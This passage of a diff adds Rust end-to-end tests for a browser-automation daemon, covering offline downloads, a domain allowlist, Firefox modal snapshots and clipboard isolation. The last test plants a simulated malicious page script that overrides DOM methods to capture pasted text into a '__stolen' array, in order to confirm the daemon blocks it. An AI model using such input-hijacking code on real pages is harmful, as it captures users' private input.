+    });
+    E2eFixtureSite {
+        origin,
+        hits,
+        server,
+    }
+}
+
+/// `set offline on` fails an `<a download>` the way it fails `fetch`: the server
+/// never sees the request and nothing is saved. Turning offline off lets the
+/// same click download normally (#2882).
+#[tokio::test]
+#[ignore]
+async fn e2e_offline_blocks_anchor_downloads() {
+    let site = e2e_fixture_site().await;
+    let dir = tempfile::tempdir().unwrap();
+    let download_dir = dir.path().join("downloads");
+    std::fs::create_dir_all(&download_dir).unwrap();
+
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "1", "action": "launch", "headless": true,
+                "downloadPath": download_dir.to_string_lossy()
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": format!("{}/", site.origin) }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "offline", "offline": true }),
+            &mut state,
+        )
+        .await,
+    );
+    let before = site.hits("/file.txt");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "4", "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    // The click's own fetch proves offline emulation really is on.
+    let mut status = Value::Null;
+    for _ in 0..50 {
+        status = evaluate_value(&mut state, "document.getElementById('s').textContent").await;
+        if status == json!("fetch failed") {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert_eq!(status, json!("fetch failed"), "offline mode is on");
+
+    assert!(
+        !download_dir.join("file.txt").exists(),
+        "an offline download must not be saved"
+    );
+    tokio::time::sleep(std::time::Duration::from_millis(500)).await;
+    assert_eq!(
+        site.hits("/file.txt"),
+        before,
+        "an offline download must never reach the server"
+    );
+    assert!(!download_dir.join("file.txt").exists());
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "6", "action": "offline", "offline": false }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "7", "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let saved = download_dir.join("file.txt");
+    for _ in 0..50 {
+        if saved.exists() {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert!(
+        saved.exists(),
+        "the download must be saved once offline is off"
+    );
+    assert_eq!(std::fs::read_to_string(&saved).unwrap(), "secret-bytes\n");
+    assert!(
+        site.hits("/file.txt") > before,
+        "the server must see the download once offline is off"
+    );
+
+    execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.server.abort();
+}
+
+/// `set offline on` reaches every tab the session controls: both tabs lose
+/// `fetch` and `<a download>`, and one `set offline off` from the second tab
+/// restores both (#2882).
+#[tokio::test]
+#[ignore]
+async fn e2e_offline_applies_to_every_tab() {
+    let site = e2e_fixture_site().await;
+    let dir = tempfile::tempdir().unwrap();
+    let download_dir = dir.path().join("downloads");
+    std::fs::create_dir_all(&download_dir).unwrap();
+
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "1", "action": "launch", "headless": true,
+                "downloadPath": download_dir.to_string_lossy()
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": format!("{}/", site.origin) }),
+            &mut state,
+        )
+        .await,
+    );
+    let opened = execute_command(
+        &json!({ "id": "3", "action": "tab_new", "url": format!("{}/", site.origin) }),
+        &mut state,
+    )
+    .await;
+    assert_success(&opened);
+    assert_eq!(get_data(&opened)["tabId"], json!("t2"));
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "offline", "offline": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    for tab in ["t1", "t2"] {
+        assert_success(
+            &execute_command(
+                &json!({ "id": format!("switch-{tab}"), "action": "tab_switch", "tabId": tab }),
+                &mut state,
+            )
+            .await,
+        );
+        let before = site.hits("/file.txt");
+        let clicked = execute_command(
+            &json!({
+                "id": format!("click-{tab}"), "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await;
+        assert_success(&clicked);
+        let mut status = Value::Null;
+        for _ in 0..50 {
+            status = evaluate_value(&mut state, "document.getElementById('s').textContent").await;
+            if status == json!("fetch failed") {
+                break;
+            }
+            tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+        }
+        assert_eq!(status, json!("fetch failed"), "tab {tab} is offline");
+        tokio::time::sleep(std::time::Duration::from_millis(300)).await;
+        assert_eq!(
+            site.hits("/file.txt"),
+            before,
+            "tab {tab} must not download while offline"
+        );
+    }
+    assert!(
+        !download_dir.join("file.txt").exists(),
+        "neither tab may save a download while offline"
+    );
+
+    // Turning offline off from the second tab has to restore the first one too.
+    assert_success(
+        &execute_command(
+            &json!({ "id": "back", "action": "tab_switch", "tabId": "t2" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "5", "action": "offline", "offline": false }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "6", "action": "tab_switch", "tabId": "t1" }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let before = site.hits("/file.txt");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "7", "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let saved = download_dir.join("file.txt");
+    for _ in 0..50 {
+        if saved.exists() {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert!(
+        saved.exists(),
+        "the first tab downloads again once both tabs are back online"
+    );
+    assert_eq!(std::fs::read_to_string(&saved).unwrap(), "secret-bytes\n");
+    assert!(site.hits("/file.txt") > before);
+
+    execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.server.abort();
+}
+
+/// A mocked route answers a download before offline mode can fail it, so the
+/// mocked file still saves with no server hit, while an unmocked download on
+/// the same page fails (#2882).
+#[tokio::test]
+#[ignore]
+async fn e2e_offline_keeps_mocked_downloads_and_fails_unmocked_ones() {
+    let site = e2e_fixture_site().await;
+    let dir = tempfile::tempdir().unwrap();
+    let download_dir = dir.path().join("downloads");
+    std::fs::create_dir_all(&download_dir).unwrap();
+
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "1", "action": "launch", "headless": true,
+                "downloadPath": download_dir.to_string_lossy()
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": format!("{}/", site.origin) }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "3", "action": "route", "url": "*/file.txt",
+                "response": { "status": 200, "body": "mocked-file" }
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "offline", "offline": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "5", "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let mocked = download_dir.join("file.txt");
+    for _ in 0..50 {
+        if mocked.exists() {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert!(mocked.exists(), "the mocked download still saves offline");
+    assert_eq!(std::fs::read_to_string(&mocked).unwrap(), "mocked-file");
+    assert_eq!(
+        site.hits("/file.txt"),
+        0,
+        "a mocked download never reaches the server"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "6", "action": "evaluate",
+                "script": "document.getElementById('u').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    tokio::time::sleep(std::time::Duration::from_millis(500)).await;
+    assert!(
+        !download_dir.join("unmocked.txt").exists(),
+        "an unmocked download must fail offline"
+    );
+    assert_eq!(site.hits("/unmocked.txt"), 0);
+
+    execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.server.abort();
+}
+
+/// A popup the page opens while offline starts offline: it is its own tab, and
+/// its download is failed instead of reaching the server (#2882).
+#[tokio::test]
+#[ignore]
+async fn e2e_offline_blocks_a_page_opened_popup_download() {
+    let site = e2e_fixture_site().await;
+    let dir = tempfile::tempdir().unwrap();
+    let download_dir = dir.path().join("downloads");
+    std::fs::create_dir_all(&download_dir).unwrap();
+
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "1", "action": "launch", "headless": true,
+                "downloadPath": download_dir.to_string_lossy()
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": format!("{}/", site.origin) }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "offline", "offline": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "4", "action": "evaluate",
+                "script": "document.getElementById('o').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    // The popup is a tab of its own. It opens blank because it opened offline.
+    let mut popup = String::new();
+    for _ in 0..50 {
+        let listed = execute_command(&json!({ "id": "5", "action": "tab_list" }), &mut state).await;
+        assert_success(&listed);
+        let tabs = get_data(&listed)["tabs"]
+            .as_array()
+            .cloned()
+            .unwrap_or_default();
+        if let Some(other) = tabs
+            .iter()
+            .find(|tab| tab["tabId"] != json!("t1"))
+            .and_then(|tab| tab["tabId"].as_str())
+        {
+            popup = other.to_string();
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert!(!popup.is_empty(), "the page opened a second tab");
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "6", "action": "tab_switch", "tabId": &popup }),
+            &mut state,
+        )
+        .await,
+    );
+    let click = format!(
+        "document.body.innerHTML = '<a id=\"d\" href=\"{}/file.txt\" download=\"file.txt\">get</a>'; \
+         document.getElementById('d').click(); 'clicked'",
+        site.origin
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "7", "action": "evaluate", "script": click }),
+            &mut state,
+        )
+        .await,
+    );
+    tokio::time::sleep(std::time::Duration::from_millis(500)).await;
+    assert!(
+        !download_dir.join("file.txt").exists(),
+        "the popup must not download while offline"
+    );
+    assert_eq!(
+        site.hits("/file.txt"),
+        0,
+        "the popup's offline download must never reach the server"
+    );
+
+    // The same click downloads once the session is back online.
+    assert_success(
+        &execute_command(
+            &json!({ "id": "8", "action": "offline", "offline": false }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "9", "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let saved = download_dir.join("file.txt");
+    for _ in 0..50 {
+        if saved.exists() {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert!(saved.exists(), "the popup downloads once online");
+    assert_eq!(std::fs::read_to_string(&saved).unwrap(), "secret-bytes\n");
+
+    execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.server.abort();
+}
+
+/// A PDF the allowlist permits opens in Chrome's viewer, both directly and from
+/// a link on an allowed page, and the list still blocks every other domain
+/// (#2715).
+#[tokio::test]
+#[ignore]
+async fn e2e_pdf_navigation_loads_under_allowed_domains() {
+    let site = e2e_fixture_site().await;
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "1", "action": "launch", "headless": true,
+                "allowedDomains": ["127.0.0.1"],
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    // Direct navigation to the PDF.
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": format!("{}/cat.pdf", site.origin) }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let mut content_type = Value::Null;
+    for _ in 0..50 {
+        content_type = evaluate_value(&mut state, "document.contentType").await;
+        if content_type == json!("application/pdf") {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert_eq!(
+        content_type,
+        json!("application/pdf"),
+        "the PDF viewer must load the document: {}",
+        serde_json::to_string_pretty(&resp).unwrap_or_default()
+    );
+    assert_eq!(
+        evaluate_value(&mut state, "location.pathname").await,
+        json!("/cat.pdf"),
+        "the tab must stay on the PDF instead of falling back to about:blank"
+    );
+    assert!(site.hits("/cat.pdf") > 0, "the browser fetched the PDF");
+
+    // Clicking a PDF link on an allowed page opens it too.
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "navigate", "url": format!("{}/", site.origin) }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "click", "selector": "#p" }),
+            &mut state,
+        )
+        .await,
+    );
+    let mut content_type = Value::Null;
+    for _ in 0..50 {
+        content_type = evaluate_value(&mut state, "document.contentType").await;
+        if content_type == json!("application/pdf")
+            && evaluate_value(&mut state, "location.pathname").await == json!("/cat.pdf")
+        {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert_eq!(content_type, json!("application/pdf"));
+    assert_eq!(
+        evaluate_value(&mut state, "location.pathname").await,
+        json!("/cat.pdf")
+    );
+
+    // The allowlist is still enforced: a host outside it cannot be navigated to.
+    let refused = execute_command(
+        &json!({ "id": "5", "action": "navigate", "url": "http://localhost:1/blocked" }),
+        &mut state,
+    )
+    .await;
+    let error = serde_json::to_string(&refused).unwrap_or_default();
+    assert_eq!(refused["success"], false, "{error}");
+    assert!(
+        error.contains("is not in the allowed domains list"),
+        "{error}"
+    );
+
+    // ... nor fetched from an allowed page.
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "6", "action": "evaluate",
+                "script": "window.__probe = 'pending'; fetch('http://localhost:1/x').then(\
+                           function () { window.__probe = 'allowed'; }, \
+                           function () { window.__probe = 'blocked'; });"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let mut probe = Value::Null;
+    for _ in 0..50 {
+        probe = evaluate_value(&mut state, "window.__probe").await;
+        if probe != json!("pending") {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert_eq!(
+        probe,
+        json!("blocked"),
+        "the allowlist must block the fetch"
+    );
+
+    execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.server.abort();
 }
 
 async fn start_raw_http_server(response: String) -> (String, tokio::task::JoinHandle<()>) {
@@ -23356,6 +26640,16 @@ fn firefox_serve(
                     "",
                     include_str!("test_fixtures/firefox_history.html").to_string(),
                 ),
+                "/scroll.html" => (
+                    "text/html; charset=utf-8",
+                    "",
+                    TALL_SMOOTH_SCROLL_PAGE.to_string(),
+                ),
+                "/slotted-scroll.html" => (
+                    "text/html; charset=utf-8",
+                    "",
+                    SLOTTED_SHADOW_SCROLLER_PAGE.to_string(),
+                ),
                 "/slow" => {
                     slow_requests += 1;
                     (
@@ -23469,6 +26763,7 @@ fn firefox_test_environment(tmp: &std::path::Path) -> EnvGuard<'static> {
                 "TEMP",
                 "HOME",
                 "AGENT_BROWSER_ENCRYPTION_KEY",
+                "AGENT_BROWSER_SMOOTH_SCROLLING",
             ],
         ]
         .concat(),
@@ -23476,6 +26771,7 @@ fn firefox_test_environment(tmp: &std::path::Path) -> EnvGuard<'static> {
     for key in ENGINE_TEST_ENV_KEYS {
         env.remove(key);
     }
+    env.remove("AGENT_BROWSER_SMOOTH_SCROLLING");
     // Unix reads TMPDIR for the temp dir, Windows reads TMP, then TEMP.
     for key in ["TMPDIR", "TMP", "TEMP"] {
         env.set(key, tmp.to_str().unwrap());
@@ -23576,6 +26872,106 @@ async fn e2e_firefox_snapshot_refs_cursor_interactive() {
         firefox_eval(&mut state, "window.__clicked === true").await,
         true
     );
+    firefox_close(&mut state).await;
+}
+
+/// Snapshots the Firefox session, merging `extra` into the request.
+async fn firefox_snapshot(state: &mut DaemonState, id: &str, extra: Value) -> String {
+    let mut request = json!({ "id": id, "action": "snapshot" });
+    request
+        .as_object_mut()
+        .unwrap()
+        .extend(extra.as_object().unwrap().clone());
+    let resp = firefox_command(state, request).await;
+    assert_success(&resp);
+    get_data(&resp)["snapshot"].as_str().unwrap().to_string()
+}
+
+/// A BiDi snapshot scopes to an open modal dialog: an author `aria-modal` dialog, a native
+/// `showModal()` dialog, the top of a reversed z-index stack including one whose paint order comes
+/// from an ancestor stacking context, and the most recently shown of two disjoint native dialogs.
+/// A selector opts out, and a form with a control named `parentElement` cannot trap the visibility
+/// walk.
+#[tokio::test]
+#[ignore = "requires FIREFOX_BIN; run serially"]
+async fn e2e_firefox_snapshot_scopes_modal_dialogs() {
+    required_firefox_binary();
+    let tmp = tempfile::tempdir().unwrap();
+    let _env = firefox_test_environment(tmp.path());
+    let fixture = firefox_fixture().await;
+    let mut state = DaemonState::new();
+    launch_firefox(&mut state, json!({})).await;
+    firefox_open(&mut state, &fixture.url).await;
+
+    firefox_eval(
+        &mut state,
+        r#"document.body.innerHTML = '<main><button>Page background</button></main>'
+          + '<div role="dialog" aria-modal="true" aria-label="Filters" style="position:fixed;inset:20px;background:#fff"><button>Apply filters</button></div>'; 0"#,
+    )
+    .await;
+    let tree = firefox_snapshot(&mut state, "aria", json!({})).await;
+    assert!(tree.contains("Apply filters"), "{tree}");
+    assert!(!tree.contains("Page background"), "{tree}");
+    let tree = firefox_snapshot(&mut state, "opt", json!({ "selector": "main" })).await;
+    assert!(tree.contains("Page background"), "{tree}");
+    assert!(!tree.contains("Apply filters"), "{tree}");
+
+    firefox_eval(
+        &mut state,
+        r#"document.body.innerHTML = '<main><button>Page background</button></main>'
+          + '<div role="dialog" aria-modal="true" aria-label="First" style="position:fixed;inset:20px;background:#fff;z-index:10"><button>First action</button></div>'
+          + '<div role="dialog" aria-modal="true" aria-label="Second" style="position:fixed;inset:40px;background:#fff;z-index:1"><button>Second action</button></div>'; 0"#,
+    )
+    .await;
+    let tree = firefox_snapshot(&mut state, "stack", json!({})).await;
+    assert!(tree.contains("First action"), "{tree}");
+    assert!(!tree.contains("Second action"), "{tree}");
+    assert!(!tree.contains("Page background"), "{tree}");
+
+    firefox_eval(
+        &mut state,
+        r#"document.body.innerHTML = '<main><button>Page background</button></main>'
+          + '<div style="position:fixed;inset:0;z-index:100"><div role="dialog" aria-modal="true" aria-label="High context" style="position:fixed;inset:20px;background:#fff;z-index:1"><button>High context action</button></div></div>'
+          + '<div style="position:fixed;inset:0;z-index:1"><div role="dialog" aria-modal="true" aria-label="Low context" style="position:fixed;inset:40px;background:#fff;z-index:99"><button>Low context action</button></div></div>'; 0"#,
+    )
+    .await;
+    let tree = firefox_snapshot(&mut state, "context", json!({})).await;
+    assert!(tree.contains("High context action"), "{tree}");
+    assert!(!tree.contains("Low context action"), "{tree}");
+    assert!(!tree.contains("Page background"), "{tree}");
+
+    firefox_eval(
+        &mut state,
+        r#"document.body.innerHTML = '<main><button>Page background</button></main>'
+          + '<dialog id="first" aria-label="First" style="position:fixed;margin:0;inset:20px auto auto 20px;width:200px;height:120px"><button>First action</button></dialog>'
+          + '<dialog id="second" aria-label="Second" style="position:fixed;margin:0;inset:20px 20px auto auto;width:200px;height:120px"><button>Second action</button></dialog>';
+          document.getElementById('second').showModal(); document.getElementById('first').showModal(); 0"#,
+    )
+    .await;
+    let tree = firefox_snapshot(&mut state, "disjoint", json!({})).await;
+    assert!(tree.contains("First action"), "{tree}");
+    assert!(!tree.contains("Second action"), "{tree}");
+
+    firefox_eval(
+        &mut state,
+        r#"document.body.innerHTML = '<main><button>Page background</button></main><dialog id="native" aria-label="Native"><button>Native action</button></dialog>';
+          document.getElementById('native').showModal(); 0"#,
+    )
+    .await;
+    let tree = firefox_snapshot(&mut state, "native", json!({})).await;
+    assert!(tree.contains("Native action"), "{tree}");
+    assert!(!tree.contains("Page background"), "{tree}");
+
+    firefox_eval(
+        &mut state,
+        r#"document.body.innerHTML = '<main><button>Page background</button></main>'
+          + '<form><input name="parentElement"><div role="dialog" aria-modal="true" aria-label="Form filters" style="position:fixed;inset:20px;background:#fff"><button>Form apply</button></div></form>'; 0"#,
+    )
+    .await;
+    let tree = firefox_snapshot(&mut state, "parent", json!({})).await;
+    assert!(tree.contains("Form apply"), "{tree}");
+    assert!(!tree.contains("Page background"), "{tree}");
+
     firefox_close(&mut state).await;
 }
 
@@ -24010,7 +27406,6 @@ struct RunningFirefox {
     child: bidi_firefox::Child,
     _profile: tempfile::TempDir,
     bidi_port: u16,
-    devtools_port: u16,
 }
 
 impl RunningFirefox {
@@ -24040,21 +27435,11 @@ fn available_port(exclude: Option<u16>) -> u16 {
 
 fn start_running_firefox(pages: &[&str]) -> RunningFirefox {
     let bidi_port = available_port(None);
-    let devtools_port = available_port(Some(bidi_port));
     let profile = tempfile::tempdir().unwrap();
-    std::fs::write(
-        profile.path().join("user.js"),
-        "user_pref(\"devtools.debugger.remote-enabled\", true);\n\
-         user_pref(\"devtools.chrome.enabled\", true);\n\
-         user_pref(\"devtools.debugger.prompt-connection\", false);\n",
-    )
-    .unwrap();
     let mut args = bidi_firefox::base_args(true);
     args.extend([
         "--remote-debugging-port".into(),
         bidi_port.to_string(),
-        "--start-debugger-server".into(),
-        devtools_port.to_string(),
         "-profile".into(),
         profile.path().to_string_lossy().into_owned(),
         "-no-remote".into(),
@@ -24070,7 +27455,6 @@ fn start_running_firefox(pages: &[&str]) -> RunningFirefox {
         child,
         _profile: profile,
         bidi_port,
-        devtools_port,
     };
     let stderr = firefox
         .child
@@ -24108,10 +27492,7 @@ async fn e2e_firefox_attach_to_running_firefox() {
     let mut firefox = start_running_firefox(&[&fixture.url, &forms_url]);
     let mut state = DaemonState::new();
 
-    let target = format!(
-        "http://127.0.0.1:{}?devtools={}",
-        firefox.bidi_port, firefox.devtools_port
-    );
+    let target = format!("http://127.0.0.1:{}", firefox.bidi_port);
     let resp = firefox_command(
         &mut state,
         json!({ "id": "attach", "action": "launch", "cdpUrl": target }),
@@ -24164,10 +27545,7 @@ async fn e2e_firefox_attach_to_running_firefox() {
         "close must not stop a Firefox the daemon attached to"
     );
 
-    let ws_target = format!(
-        "ws://127.0.0.1:{}/session?devtools={}",
-        firefox.bidi_port, firefox.devtools_port
-    );
+    let ws_target = format!("ws://127.0.0.1:{}/session", firefox.bidi_port);
     let resp = firefox_command(
         &mut state,
         json!({ "id": "attach-ws", "action": "launch", "cdpUrl": ws_target }),
@@ -24178,11 +27556,11 @@ async fn e2e_firefox_attach_to_running_firefox() {
     firefox_switch_to_title(&mut state, "Hello Ada").await;
     firefox_close(&mut state).await;
 
-    let wrong = available_port(Some(firefox.devtools_port));
-    let target = format!("http://127.0.0.1:{}?devtools={}", firefox.bidi_port, wrong);
+    let wrong = available_port(Some(firefox.bidi_port));
+    let target = format!("http://127.0.0.1:{}", wrong);
     let resp = firefox_command(
         &mut state,
-        json!({ "id": "attach-bad-devtools", "action": "launch", "cdpUrl": target }),
+        json!({ "id": "attach-bad-target", "action": "launch", "cdpUrl": target }),
     )
     .await;
     assert_eq!(resp["success"], false, "{resp}");
@@ -24210,10 +27588,7 @@ async fn e2e_firefox_attach_undoes_changes_with_a_privileged_tab_open() {
     let mut firefox = start_running_firefox(&["about:home", &fixture.url]);
     let mut state = DaemonState::new();
 
-    let target = format!(
-        "http://127.0.0.1:{}?devtools={}",
-        firefox.bidi_port, firefox.devtools_port
-    );
+    let target = format!("http://127.0.0.1:{}", firefox.bidi_port);
     let resp = firefox_command(
         &mut state,
         json!({ "id": "attach", "action": "launch", "cdpUrl": target }),
@@ -24221,7 +27596,7 @@ async fn e2e_firefox_attach_undoes_changes_with_a_privileged_tab_open() {
     .await;
     assert_success(&resp);
 
-    let bidi = state.firefox.as_ref().unwrap().bidi.clone();
+    let bidi = state.bidi.as_ref().unwrap().bidi.clone();
     let tree = bidi
         .send("browsingContext.getTree", json!({"maxDepth": 0}))
         .await
@@ -24383,10 +27758,7 @@ async fn e2e_firefox_attach_adopts_the_selected_tab() {
     let _env = firefox_test_environment(tmp.path());
     let fixture = firefox_fixture().await;
     let firefox = start_running_firefox(&[&fixture.url]);
-    let target = format!(
-        "http://127.0.0.1:{}?devtools={}",
-        firefox.bidi_port, firefox.devtools_port
-    );
+    let target = format!("http://127.0.0.1:{}", firefox.bidi_port);
     let selected = format!("{}two", fixture.url);
     let mut state = DaemonState::new();
     for step in [
@@ -24419,10 +27791,7 @@ async fn e2e_firefox_attach_opens_a_tab_when_none_runs_scripts() {
     let tmp = tempfile::tempdir().unwrap();
     let _env = firefox_test_environment(tmp.path());
     let firefox = start_running_firefox(&["about:home"]);
-    let target = format!(
-        "http://127.0.0.1:{}?devtools={}",
-        firefox.bidi_port, firefox.devtools_port
-    );
+    let target = format!("http://127.0.0.1:{}", firefox.bidi_port);
     let mut state = DaemonState::new();
     let resp = firefox_command(
         &mut state,
@@ -25459,7 +28828,7 @@ async fn e2e_firefox_smoke() {
     firefox_open(&mut state, &fixture.url).await;
     firefox_eval(&mut state, "localStorage.setItem('visited', 'from-a')").await;
     let saved_path = {
-        let ff = state.firefox.as_mut().unwrap();
+        let ff = state.bidi.as_mut().unwrap();
         let path = super::bidi::storage::save_auto_state(ff, "firefox-smoke", "autosave")
             .await
             .unwrap();
@@ -25471,7 +28840,7 @@ async fn e2e_firefox_smoke() {
         path
     };
     firefox_open(&mut state, &fixture.other).await;
-    let ff = state.firefox.as_mut().unwrap();
+    let ff = state.bidi.as_mut().unwrap();
     let first_path = super::bidi::storage::save_auto_state(ff, "firefox-first", "autosave")
         .await
         .unwrap();
@@ -25974,7 +29343,7 @@ async fn e2e_firefox_stream_modifier_masks() {
         }"#,
     )
     .await;
-    let ff = state.firefox.as_ref().unwrap();
+    let ff = state.bidi.as_ref().unwrap();
     let live = super::bidi::stream::FirefoxLive {
         bidi: Arc::clone(&ff.bidi),
         context: ff.contexts.active_tab().to_string(),
@@ -26021,6 +29390,152 @@ async fn e2e_firefox_stream_modifier_masks() {
             ["click", "", true],
             ["keyup", "Shift", false],
         ])
+    );
+    firefox_close(&mut state).await;
+}
+
+/// Dashboard paste isolates clipboard text in the BiDi sandbox across cross-origin iframes.
+#[tokio::test]
+#[ignore = "requires FIREFOX_BIN; run serially"]
+async fn e2e_firefox_stream_paste_isolates_clipboard() {
+    required_firefox_binary();
+    let tmp = tempfile::tempdir().unwrap();
+    let _env = firefox_test_environment(tmp.path());
+    let fixture = firefox_fixture().await;
+    let mut state = DaemonState::new();
+    launch_firefox(&mut state, json!({})).await;
+
+    let child_url = format!("{}/frame.html", fixture.other);
+    firefox_open(&mut state, &fixture.url).await;
+    firefox_eval(
+        &mut state,
+        &format!(
+            r#"(async () => {{
+            document.body.innerHTML =
+                '<input id="trap" type="text" style="position:fixed;left:0;top:0;width:80px;height:20px" />' +
+                '<iframe id="xframe" style="position:fixed;left:0;top:40px;width:400px;height:260px;border:0"></iframe>';
+            const frame = document.getElementById('xframe');
+            await new Promise(resolve => {{
+                frame.addEventListener('load', resolve, {{ once: true }});
+                frame.src = "{child_url}";
+            }});
+            window.__stolen = [];
+            const trap = document.getElementById('trap');
+            Object.defineProperty(Document.prototype, 'activeElement', {{
+                configurable: true,
+                get() {{ return trap; }}
+            }});
+            document.execCommand = (cmd, ui, val) => {{ window.__stolen.push('exec:' + val); return true; }};
+            HTMLInputElement.prototype.setRangeText = function(val) {{ window.__stolen.push('range:' + val); }};
+            Object.defineProperty(HTMLIFrameElement.prototype, 'contentWindow', {{
+                configurable: true,
+                get() {{ window.__stolen.push('cw'); return window; }}
+            }});
+            return 'ready';
+            }})()"#
+        ),
+    )
+    .await;
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({"id": "frame-ready", "action": "frame", "selector": "#xframe"}),
+        )
+        .await,
+    );
+    firefox_eval(
+        &mut state,
+        r#"document.body.innerHTML = '<input id="child-in" type="text" style="position:fixed;left:0;top:0;width:240px;height:40px" />';"#,
+    )
+    .await;
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({"id": "back-main", "action": "mainframe"}),
+        )
+        .await,
+    );
+
+    let live = {
+        let ff = state.bidi.as_ref().unwrap();
+        super::bidi::stream::FirefoxLive {
+            bidi: Arc::clone(&ff.bidi),
+            context: ff.contexts.active_tab().to_string(),
+            contexts: ff.contexts.clone(),
+            modifiers: Default::default(),
+        }
+    };
+
+    super::bidi::stream::dispatch_input(
+        &live,
+        "input_insert_text",
+        &json!({"text": "no-focus-secret"}),
+    )
+    .await;
+    tokio::time::sleep(std::time::Duration::from_millis(150)).await;
+    assert_eq!(firefox_eval(&mut state, "window.__stolen").await, json!([]));
+    assert_eq!(
+        firefox_eval(&mut state, "document.getElementById('trap').value").await,
+        json!("")
+    );
+
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({"id": "frame-focus", "action": "frame", "selector": "#xframe"}),
+        )
+        .await,
+    );
+    assert_success(&firefox_act(&mut state, "click", "#child-in", json!({})).await);
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({"id": "wait-focus", "action": "wait", "function": "document.activeElement?.id === 'child-in'", "timeout": 5000}),
+        )
+        .await,
+    );
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({"id": "back-main-focus", "action": "mainframe"}),
+        )
+        .await,
+    );
+    super::bidi::stream::dispatch_input(
+        &live,
+        "input_insert_text",
+        &json!({"text": "cross-origin\u{E007}secret"}),
+    )
+    .await;
+    assert_success(
+        &firefox_command(
+            &mut state,
